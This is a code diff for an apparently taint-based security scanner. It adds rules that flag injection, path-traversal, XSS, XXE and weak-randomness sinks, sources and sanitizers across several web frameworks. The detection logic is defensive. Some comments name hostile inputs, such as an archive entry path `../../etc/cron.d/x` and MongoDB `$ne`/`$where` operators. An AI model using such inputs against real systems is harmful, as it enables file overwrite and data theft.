         "eval" | "exec" | "compile" if f == n => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
         "open" if f == "open" || f == "io.open" || f == "codecs.open" => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
         "send_file" if f == n || f.ends_with("flask.send_file") => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
+        // archives and compressed files opened by path
+        "open" | "TarFile" | "BZ2File" | "GzipFile" | "LZMAFile" | "ZipFile"
+            if ["tarfile.", "bz2.", "gzip.", "lzma.", "zipfile."].iter().any(|m| f.starts_with(m)) || matches!(f, "TarFile" | "BZ2File" | "GzipFile" | "ZipFile") =>
+        {
+            out.push(sm("path-traversal", ArgSel::Idx(&[0])))
+        }
+        // an upload saved where the path says (werkzeug FileStorage.save, Pillow Image.save)
+        "save" if ci.nargs >= 1 && {
+            let r = ci.recv.to_ascii_lowercase();
+            // Django storages too (FileSystemStorage / default_storage.save(name, content)): older Django keeps `..` in the name
+            r == "f" || r.contains("storage") || r == "shelf" || r == "fs" || ["file", "upload", "image", "img", "photo", "avatar", "attachment", "document", "picture"].iter().any(|k| r == *k || r.ends_with(k))
+        } => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
         "remove" | "unlink" | "rmdir" | "removedirs" | "listdir" | "makedirs" if f.starts_with("os.") => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
         "rmtree" | "copy" | "copyfile" | "move" if f.starts_with("shutil.") => out.push(sm("path-traversal", ArgSel::Idx(&[0, 1]))),
         "loads" | "load" if ci.full_is(&["pickle.loads", "pickle.load", "cPickle.loads", "marshal.loads", "dill.loads", "shelve.open"]) => {
@@ -408,12 +718,21 @@ fn python_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         "decode" if f == "jsonpickle.decode" => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
         "render_template_string" | "from_string" => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
         "Template" if f == "Template" || f == "jinja2.Template" => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
-        "Markup" | "mark_safe" | "HttpResponse" => out.push(sm("xss", ArgSel::Idx(&[0]))),
+        "Markup" | "mark_safe" | "HttpResponse" | "HTMLResponse" => out.push(sm("xss", ArgSel::Idx(&[0]))),
+        // Starlette / FastAPI / aiohttp responses told they carry HTML
+        "Response" if ci.kwargs.iter().any(|(k, v)| (k == "media_type" || k == "content_type") && v.contains("html")) => out.push(sm("xss", ArgSel::Idx(&[0]))),
         "get" | "post" | "put" | "delete" | "head" | "patch" | "request" if f.starts_with("requests.") || f.starts_with("httpx.") => {
             out.push(sm("ssrf", if n == "request" { ArgSel::Idx(&[1]) } else { ArgSel::Idx(&[0]) }))
         }
         "urlopen" | "Request" if f.contains("urllib") || f == n => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
-        "redirect" | "HttpResponseRedirect" => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+        "redirect" | "HttpResponseRedirect" | "HttpResponsePermanentRedirect" | "RedirectResponse" => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+        // pymongo / motor: a filter dict from the request can carry operators ($ne, $where, $regex)
+        "find" | "find_one" | "find_one_and_update" | "find_one_and_delete" | "find_one_and_replace" | "update_one" | "update_many" | "replace_one" | "delete_one"
+        | "delete_many" | "count_documents" | "aggregate" | "distinct"
+            if ci.file.contains("pymongo") || ci.file.contains("motor") || ci.file.contains("mongoengine") || ci.file.contains("MongoClient") =>
+        {
+            out.push(SinkMatch { rule: "nosql-injection", args: ArgSel::Idx(if n == "distinct" { &[1] } else { &[0] }), object_only: true })
+        }
         // aiohttp raises a redirect class with the target; `redirect_class` is the usual name for a configurable one
         "HTTPFound" | "HTTPMovedPermanently" | "HTTPSeeOther" | "HTTPTemporaryRedirect" | "HTTPPermanentRedirect" | "redirect_class" => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
         // cherrypy
@@ -437,6 +756,17 @@ fn python_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
     }
 }
 
+/// libxmljs entity expansion on: `{ noent: true }` in the call, or an options object with it in the file.
+fn js_noent(ci: &CallInfo) -> bool {
+    if ci.kwargs.iter().any(|(k, v)| k == "noent" && v.trim() == "true") {
+        return true;
+    }
+    ci.file.lines().any(|l| {
+        let t = l.trim_start();
+        !t.starts_with("//") && !t.starts_with('*') && t.replace(' ', "").contains("noent:true")
+    })
+}
+
 fn js_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
     let f = ci.full;
     let has_cp = ci.file.contains("child_process");
@@ -446,6 +776,8 @@ fn js_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         match n {
             "Function" => out.push(sm("code-injection", ArgSel::All)),
             "Script" if f.contains("vm") || ci.file.contains("'vm'") || ci.file.contains("\"vm\"") => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            // Fetch-API responses (Next.js / Remix / Hono route handlers) that declare HTML
+            "Response" | "NextResponse" if ci.kwargs.iter().any(|(k, v)| k == "headers" && v.to_ascii_lowercase().contains("text/html")) => out.push(sm("xss", ArgSel::Idx(&[0]))),
             _ => {}
         }
         return;
@@ -455,12 +787,37 @@ fn js_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         ["db", "conn", "connection", "pool", "client", "sequelize", "knex", "mysql", "pg", "sql", "database", "query", "trx", "tx", "models", "prisma"]
             .iter()
             .any(|k| r == *k || r.ends_with(&format!(".{k}")) || r.contains(k))
+            // TypeORM: DataSource, Repository, EntityManager and QueryRunner all run raw SQL with .query()
+            || ["datasource", "repository", "queryrunner", "entitymanager"].iter().any(|k| r.contains(k))
+            || ["repo", "manager", ".em"].iter().any(|k| r.ends_with(k)) || r == "em"
+    };
+    // a TypeORM query builder's clauses are raw SQL; values belong in the parameter object
+    let qb = || {
+        let r = ci.recv.to_ascii_lowercase();
+        ci.file.contains("createQueryBuilder") && (r.contains("querybuilder") || r == "qb" || r.ends_with(".qb") || r.ends_with("qb") || r.contains("builder") || r == "query" || r.ends_with("query"))
     };
     match n {
         "query" | "raw" | "execute" if dbish(ci.recv) => out.push(sm("sql-injection", ArgSel::Idx(&[0]))),
+        "where" | "andWhere" | "orWhere" | "having" | "andHaving" | "orHaving" | "orderBy" | "addOrderBy" | "groupBy" | "addGroupBy" | "select" | "addSelect" if qb() => {
+            out.push(sm("sql-injection", ArgSel::Idx(&[0])))
+        }
         "$queryRawUnsafe" | "$executeRawUnsafe" | "whereRaw" | "orderByRaw" | "havingRaw" | "joinRaw" => out.push(sm("sql-injection", ArgSel::Idx(&[0]))),
+        // pg-promise runs its first argument: db.one / many / any / none / oneOrNone / manyOrNone / result / multi
+        "one" | "many" | "any" | "none" | "oneOrNone" | "manyOrNone" | "result" | "multi" | "multiResult" if ci.file.contains("pg-promise") && dbish(ci.recv) => {
+            out.push(sm("sql-injection", ArgSel::Idx(&[0])))
+        }
+        // sqlite3 / better-sqlite3: db.all / get / run / each / exec / prepare
+        "all" | "get" | "run" | "each" | "exec" | "prepare" if (ci.file.contains("sqlite3") || ci.file.contains("better-sqlite")) && dbish(ci.recv) && ci.nargs >= 1 => {
+            out.push(sm("sql-injection", ArgSel::Idx(&[0])))
+        }
+        // libxmljs with { noent: true } expands external entities: the document can read local files (XXE)
+        "parseXml" | "parseXmlString" | "parseXmlAsync" | "parseXmlStringAsync" if ci.file.contains("libxml") && js_noent(ci) => out.push(sm("xxe", ArgSel::Idx(&[0]))),
         "exec" | "execSync" if has_cp && (ci.recv.is_empty() || ci.recv.contains("child_process") || ci.recv == "cp" || ci.recv.ends_with("childProcess")) => {
             out.push(sm("command-injection", ArgSel::Idx(&[0])))
+        }
+        // with { shell: true } the argument list is joined into one shell command line too
+        "spawn" | "spawnSync" | "execFile" | "execFileSync" if has_cp && ci.kwargs.iter().any(|(k, v)| k == "shell" && v != "false") => {
+            out.push(sm("command-injection", ArgSel::Idx(&[0, 1])))
         }
         "spawn" | "spawnSync" | "execFile" | "execFileSync" if has_cp => out.push(sm("command-injection", ArgSel::Idx(&[0]))),
         "eval" if ci.recv.is_empty() || ci.recv == "window" || ci.recv == "global" => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
@@ -474,6 +831,14 @@ fn js_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         }
         "sendFile" | "download" if ci.recv_is(&[], &["res", "response", "reply"]) && ci.nargs < 2 => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
         "send" | "write" | "end" if ci.recv_is(&[], &["res", "response"]) => out.push(sm("xss", ArgSel::Idx(&[0]))),
+        // a chain that states HTML: res.type('html').send(x), res.status(200).set('Content-Type', 'text/html').send(x),
+        // reply.type('text/html').send(x) (a bare res.status(201).send(row) sends an object as JSON)
+        "send" if {
+            let r: String = ci.recv.chars().filter(|c| !c.is_whitespace()).collect();
+            let chain = |base: &str| r.starts_with(&format!("{base}.")) && r[base.len() + 1..].split(").").all(|seg| ["status(", "type(", "set(", "header(", "setHeader(", "cookie(", "vary(", "append(", "location("].iter().any(|k| seg.starts_with(k)));
+            let lr = r.to_ascii_lowercase();
+            (chain("res") || chain("response") || chain("reply") || chain("rep")) && lr.contains("html")
+        } => out.push(sm("xss", ArgSel::Idx(&[0]))),
         "write" | "writeln" if ci.recv == "document" => out.push(sm("xss", ArgSel::All)),
         "insertAdjacentHTML" => out.push(sm("xss", ArgSel::Idx(&[1]))),
         "html" | "append" | "prepend" | "after" | "before" | "replaceWith" if ci.recv.starts_with('$') || ci.recv.starts_with("jQuery") => out.push(sm("xss", ArgSel::Idx(&[0]))),
@@ -489,10 +854,15 @@ fn js_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         "render" | "compile" | "renderString" if ci.recv == "ejs" || ci.recv == "pug" || ci.recv == "Handlebars" || ci.recv == "handlebars" || ci.recv == "nunjucks" => {
             out.push(sm("template-injection", ArgSel::Idx(&[0])))
         }
-        "find" | "findOne" | "findOneAndUpdate" | "findOneAndDelete" | "updateOne" | "updateMany" | "deleteOne" | "deleteMany" | "countDocuments" | "where"
+        "find" | "findOne" | "findOneAndUpdate" | "findOneAndDelete" | "findOneAndReplace" | "updateOne" | "updateMany" | "replaceOne" | "deleteOne"
+        | "deleteMany" | "countDocuments" | "count" | "exists" | "where" | "aggregate"
             if ci.file.contains("mongo") || ci.file.contains("mongoose") =>
         {
             out.push(SinkMatch { rule: "nosql-injection", args: ArgSel::Idx(&[0]), object_only: true })
+        }
+        // (distinct(field, filter): the filter is the second argument.)
+        "distinct" if ci.file.contains("mongo") || ci.file.contains("mongoose") => {
+            out.push(SinkMatch { rule: "nosql-injection", args: ArgSel::Idx(&[1]), object_only: true })
         }
         _ => {}
     }
@@ -528,7 +898,25 @@ pub fn source_call(ci: &CallInfo, first_arg_lit: Option<&str>) -> Option<SourceH
                 "getQueryString" if req() => Some(SourceHit { channel: "the query string".into(), weak_random: false }),
                 "getInputStream" | "getReader" | "getPart" | "getParts" if req() => Some(SourceHit { channel: "the request body".into(), weak_random: false }),
                 "getPathInfo" | "getRequestURI" | "getRequestURL" | "getServletPath" if req() => Some(SourceHit { channel: "the request path".into(), weak_random: false }),
+                // WebFlux: the request off the exchange; a functional handler's request
+                "getQueryParams" | "getURI" | "getPath" if ci.recv.ends_with("getRequest()") && ci.file.contains("ServerWebExchange") => Some(SourceHit { channel: "request parameters".into(), weak_random: false }),
+                "queryParam" | "pathVariable" | "bodyToMono" | "formData" if ci.recv_is(&["ServerRequest"], &[]) => Some(SourceHit { channel: lit("request parameter"), weak_random: false }),
+                // Vaadin: what the user typed; the parameters of the address
+                "getValue" if ci.file.contains("com.vaadin.flow.component") && ci.recv_is(&["TextField", "TextArea", "EmailField", "PasswordField", "ComboBox", "Input", "ComponentValueChangeEvent"], &[]) => {
+                    Some(SourceHit { channel: "a form field".into(), weak_random: false })
+                }
+                "getQueryParameters" | "getRouteParameters" if ci.file.contains("com.vaadin.flow.router") => Some(SourceHit { channel: "the page address".into(), weak_random: false }),
+                // predictable numbers: commons-lang's RandomStringUtils, ThreadLocalRandom
+                "randomAlphanumeric" | "randomNumeric" | "randomAlphabetic" if ci.recv.ends_with("RandomStringUtils") => Some(SourceHit { channel: format!("RandomStringUtils.{n}()"), weak_random: true }),
+                "nextInt" | "nextLong" | "ints" if ci.recv.ends_with("ThreadLocalRandom.current()") => Some(SourceHit { channel: "ThreadLocalRandom".into(), weak_random: true }),
+                "incrementAndGet" | "getAndIncrement" | "addAndGet" if ci.recv_is(&["AtomicLong", "AtomicInteger", "LongAdder"], &[]) => Some(SourceHit { channel: "a counter".into(), weak_random: true }),
                 "random" if ci.full_is(&["Math.random"]) => Some(SourceHit { channel: "Math.random()".into(), weak_random: true }),
+                // an archive entry's name is whatever the archive's author wrote (`../../etc/cron.d/x`)
+                "getName" if ci.recv_ty.map_or(false, |t| t.contains("ZipEntry") || t.contains("ArchiveEntry") || t.contains("JarEntry") || t.contains("TarArchiveEntry"))
+                    || ci.recv.to_ascii_lowercase().ends_with("entry") || ci.recv == "e" && ci.file.contains("ZipEntry") =>
+                {
+                    Some(SourceHit { channel: "an archive entry name".into(), weak_random: false })
+                }
                 _ => None,
             }
         }
@@ -536,6 +924,12 @@ pub fn source_call(ci: &CallInfo, first_arg_lit: Option<&str>) -> Option<SourceH
             let reqish = ci.recv.starts_with("request.") || ci.recv == "request";
             match n {
                 "get" | "getlist" | "get_json" | "get_data" if reqish => Some(SourceHit { channel: lit("request parameter"), weak_random: false }),
+                // Tornado RequestHandler arguments and cookies
+                "get_argument" | "get_arguments" | "get_body_argument" | "get_body_arguments" | "get_query_argument" | "get_query_arguments" | "get_cookie"
+                    if ci.recv == "self" && ci.file.contains("tornado") =>
+                {
+                    Some(SourceHit { channel: format!("a request argument ({n}())"), weak_random: false })
+                }
                 "input" if ci.full == "input" => None,
                 // every module-level function of `random` is the Mersenne Twister (not `random.SystemRandom()`)
             _ if ci.recv == "random" && !matches!(n, "seed" | "SystemRandom" | "getstate" | "setstate" | "Random") => {
@@ -548,6 +942,19 @@ pub fn source_call(ci: &CallInfo, first_arg_lit: Option<&str>) -> Option<SourceH
             let reqish = ci.recv_is(&[], &["req", "request", "ctx.request"]);
             match n {
                 "get" | "header" | "param" if reqish && ci.recv != "request" => Some(SourceHit { channel: lit("request field"), weak_random: false }),
+                // the Fetch API Request (Next.js, Remix, Hono, workers): await request.json() / formData() / text()
+                "json" | "formData" | "text" | "arrayBuffer" | "blob" if ci.recv_is(&[], &["req", "request", "c.req", "ctx.req"]) => {
+                    Some(SourceHit { channel: format!("the request body ({n}())"), weak_random: false })
+                }
+                // Next.js: (await cookies()).get('name'), (await headers()).get('name')
+                "get" | "getAll" if ci.file.contains("next/headers") && { let r = ci.recv.to_ascii_lowercase(); r.contains("cookie") || r.contains("header") } => {
+                    let r = ci.recv.to_ascii_lowercase();
+                    Some(SourceHit { channel: if r.contains("cookie") { "a cookie (cookies())".into() } else { "an HTTP header (headers())".into() }, weak_random: false })
+                }
+                // Fastify multipart: await req.file() (its fields, filename, stream), req.files(), req.parts(), req.saveRequestFiles()
+                "file" | "files" | "parts" | "saveRequestFiles" if ci.recv_is(&[], &["req", "request"]) => {
+                    Some(SourceHit { channel: format!("an uploaded form ({n}())"), weak_random: false })
+                }
                 "random" if ci.full == "Math.random" => Some(SourceHit { channel: "Math.random()".into(), weak_random: true }),
                 _ => None,
             }
@@ -577,6 +984,7 @@ pub fn source_member(lang: Lang, text: &str) -> Option<String> {
                 ("request.cookies", "cookies"),
                 ("request.headers", "HTTP headers"),
                 ("request.files", "uploaded files"),
+                ("request.FILES", "uploaded files"),
                 ("request.GET", "query parameters"),
                 ("request.POST", "form fields"),
                 ("request.body", "the request body"),
@@ -615,12 +1023,21 @@ pub fn source_member(lang: Lang, text: &str) -> Option<String> {
                     ("originalUrl", "the request URL"),
                     ("path", "the request path"),
                     ("hostname", "the Host header"),
+                    ("nextUrl", "the request URL"),
+                    ("files", "uploaded file"),
+                    ("file", "uploaded file"),
                 ] {
                     let pre = format!("{base}.{p}");
                     if t == pre || t.starts_with(&format!("{pre}.")) || t.starts_with(&format!("{pre}[")) {
                         let field = t[pre.len()..].trim_start_matches('.').trim_start_matches('[').trim_end_matches(']').trim_matches('\'').trim_matches('"');
                         let field = field.split(['.', '[']).next().unwrap_or("");
-                        return Some(if field.is_empty() { what.to_string() } else { format!("the `{field}` {what}") });
+                        return Some(if field.is_empty() {
+                            what.to_string()
+                        } else if what.starts_with("the ") {
+                            format!("{what} (`{field}`)")
+                        } else {
+                            format!("the `{field}` {what}")
+                        });
                     }
                 }
             }
@@ -669,6 +1086,24 @@ pub fn sanitizer(ci: &CallInfo) -> Option<u32> {
     let n = ci.name;
     let f = ci.full;
     let all = INPUT | SECRET_CTX;
+    // an app's own HTML escaper (escape_for_html, html_escape, escapeHtmlAttr): it cleans what goes through it
+    let low = n.to_ascii_lowercase();
+    if low.contains("escape") && (low.contains("html") || low.contains("xml")) && !low.contains("unescape") {
+        return Some(XSS);
+    }
+    // an app's own filter / query escaper (escapeLdapFilter, ldapEscape, escapeXPathString, quoteXPath)
+    if (low.contains("escape") || low.contains("encode") || low.contains("quote") || low.contains("sanitiz")) && !low.contains("unescape") {
+        if low.contains("ldap") || low.contains("filter") {
+            return Some(LDAP);
+        }
+        if low.contains("xpath") {
+            return Some(XPATH);
+        }
+    }
+    // an app's own file-name cleaner (sanitizeFileName, safe_path, cleanFilename)
+    if (low.contains("sanitiz") || low.contains("safe") || low.contains("clean") || low.contains("secure")) && (low.contains("file") || low.contains("path") || low.contains("name")) && !low.contains("unsafe") {
+        return Some(PATH);
+    }
     match ci.lang {
         Lang::Java => match n {
             "encodeForHTML" | "encodeForHTMLAttribute" | "encodeForJavaScript" | "encodeForCSS" | "escapeHtml" | "escapeHtml4" | "htmlEscape" | "forHtml"
@@ -679,21 +1114,33 @@ pub fn sanitizer(ci: &CallInfo) -> Option<u32> {
             "encodeForOS" => Some(CMD),
             "encodeForURL" => Some(XSS | PATH | CMD | SQL | LDAP | XPATH),
             "encode" if f.ends_with("URLEncoder.encode") => Some(XSS | PATH | CMD | SQL | LDAP | XPATH),
-            "parseInt" | "parseLong" | "parseDouble" | "parseFloat" | "parseBoolean" | "parseShort" | "parseByte" => Some(all & !SECRET_CTX),
-            "valueOf" if ["Integer", "Long", "Double", "Float", "Boolean", "Short"].iter().any(|t| f.ends_with(&format!("{t}.valueOf"))) => Some(all & !SECRET_CTX),
+            "parseInt" | "parseLong" | "parseDouble" | "parseFloat" | "parseBoolean" | "parseShort" | "parseByte" => Some(all & !SECRET_CTX & !SIZE),
+            "valueOf" if ["Integer", "Long", "Double", "Float", "Boolean", "Short"].iter().any(|t| f.ends_with(&format!("{t}.valueOf"))) => Some(all & !SECRET_CTX & !SIZE),
             "fromString" if f.ends_with("UUID.fromString") => Some(all),
             "getName" if f.ends_with("FilenameUtils.getName") => Some(PATH),
+            // the last part of a path cannot climb out of a folder
+            "getName" if ci.recv_ty == Some("File") => Some(PATH),
+            "getFileName" => Some(PATH),
+            // where the framework put the upload, not where the client says
+            "uploadedFile" | "filePath" => Some(PATH),
             "normalize" if f.ends_with("FilenameUtils.normalize") => None,
             _ => None,
         },
         Lang::Python => match n {
-            "int" | "float" | "bool" if f == n => Some(all & !SECRET_CTX),
+            "int" | "float" | "bool" if f == n => Some(all & !SECRET_CTX & !SIZE),
             "UUID" => Some(all),
             "escape" | "clean" | "linkify" => Some(XSS),
             "quote" if f == "shlex.quote" || f == "pipes.quote" || f == "quote" && ci.file.contains("shlex") => Some(CMD),
             "quote" | "quote_plus" if f.contains("parse") || f.contains("urllib") => Some(XSS | PATH | CMD | SQL),
-            "basename" if f.ends_with("path.basename") => Some(PATH),
+            "basename" | "splitext" if f.ends_with("path.basename") || f.ends_with("path.splitext") => Some(PATH),
+            // a pydantic model's dump has the schema's fields only
+            "model_dump" | "dict" if !ci.recv.is_empty() && ci.recv != "request" && !ci.recv.starts_with("request.") => Some(MASS),
             "secure_filename" => Some(PATH),
+            // the address of one of the app's own routes
+            "url_for" | "reverse" => Some(REDIRECT | SSRF),
+            "dumps" if ci.recv == "json" => Some(LOG),
+            "min" if f == n => Some(SIZE),
+            "repr" if f == n => Some(LOG),
             "escape_filter_chars" | "escape_dn_chars" => Some(LDAP),
             "literal_eval" => Some(CODE),
             // Jinja2 autoescapes template data; jsonify answers application/json
@@ -701,16 +1148,48 @@ pub fn sanitizer(ci: &CallInfo) -> Option<u32> {
             _ => None,
         },
         _ => match n {
-            "parseInt" | "parseFloat" | "Number" | "Boolean" | "isNaN" => Some(all & !SECRET_CTX),
-            "encodeURIComponent" => Some(XSS | PATH | CMD | REDIRECT | SSRF),
+            "parseInt" | "parseFloat" | "Number" | "Boolean" | "isNaN" => Some(all & !SECRET_CTX & !SIZE),
+            "encodeURIComponent" => Some(XSS | PATH | CMD | REDIRECT | SSRF | LOG),
+            "stringify" if ci.recv == "JSON" => Some(LOG),
+            "min" if ci.recv == "Math" => Some(SIZE),
+            "clamp" => Some(SIZE),
             "escape" | "escapeHtml" | "encode" | "sanitize" | "sanitizeHtml" | "xss" | "filterXSS" | "escapeHTML" | "htmlEscape" => Some(XSS),
-            "basename" if ci.recv == "path" => Some(PATH),
+            "basename" | "extname" if ci.recv == "path" => Some(PATH),
+            // a chosen set of fields: lodash/underscore pick, a schema that drops unknown keys (zod, valibot)
+            "pick" if ci.recv == "_" || ci.recv == "lodash" || ci.recv.is_empty() => Some(MASS),
+            "parse" | "parseAsync" | "safeParse" | "safeParseAsync" if !ci.recv.is_empty() && ci.recv != "JSON" && ci.recv != "qs" && ci.recv != "querystring" && ci.recv != "url" => Some(MASS),
             "escapeId" | "format" if ci.recv == "mysql" || ci.recv == "SqlString" || ci.recv == "sqlstring" => Some(SQL),
             "quote" if ci.recv == "shellescape" || ci.recv.contains("shell") => Some(CMD),
             "String" => Some(NOSQL),
             _ => None,
         },
     }
+}
+
+/// Database lookups (ORM reads, cursor fetches): the result is stored data chosen by the
+/// arguments, not made of them. Names that only ORMs use, plus Django/SQLAlchemy managers.
+pub fn lookup_result(ci: &CallInfo) -> bool {
+    let n = ci.name;
+    let orm = matches!(
+        n,
+        "findUnique" | "findUniqueOrThrow" | "findFirst" | "findFirstOrThrow" | "findMany" | "findOne" | "findById" | "findByPk" | "findAll"
+            | "findOneBy" | "findBy" | "findOneOrFail" | "findOneByOrFail" | "findAndCountAll" | "findAndCount" | "findByIdAndUpdate"
+            | "findOneAndUpdate" | "findByIdAndDelete" | "findOneAndDelete" | "get_object_or_404" | "get_list_or_404" | "first_or_404"
+            | "get_or_404" | "fetchone" | "fetchall" | "fetchmany"
+    );
+    let manager = ci.lang == Lang::Python && matches!(n, "get" | "filter" | "first" | "all" | "exclude") && (ci.recv.ends_with(".objects") || ci.recv.contains(".objects.") || ci.recv.ends_with(".query") || ci.recv.contains(".query."));
+    orm || manager
+}
+
+/// Database writes whose arguments name the fields stored (ORM create/update/save, Django managers).
+pub fn db_write(ci: &CallInfo) -> bool {
+    let n = ci.name;
+    if ci.lang == Lang::Python {
+        return matches!(n, "create" | "update" | "get_or_create" | "update_or_create") && (ci.recv.ends_with(".objects") || ci.recv.contains(".objects."));
+    }
+    ci.lang != Lang::Java
+        && matches!(n, "create" | "createMany" | "update" | "updateMany" | "upsert" | "insert" | "insertOne" | "insertMany" | "save" | "updateOne" | "findByIdAndUpdate" | "findOneAndUpdate" | "bulkCreate" | "build")
+        && !ci.recv.is_empty()
 }
 
 /// Calls whose result carries no attacker-controlled characters (lengths, booleans, hashes).
